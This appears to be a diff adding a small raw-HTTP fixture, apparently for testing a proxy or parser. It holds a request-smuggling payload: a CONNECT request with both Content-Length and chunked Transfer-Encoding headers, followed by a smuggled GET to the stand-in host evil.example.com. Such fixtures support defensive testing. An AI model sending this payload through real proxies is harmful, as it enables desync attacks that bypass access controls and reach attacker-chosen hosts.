@@ -1,0 +1,10 @@
+CONNECT api.example.com:443 HTTP/1.1
+Host: api.example.com
+Content-Length: 4
+Transfer-Encoding: chunked
+
+0
+
+GET http://evil.example.com/ HTTP/1.1
+Host: evil.example.com
+
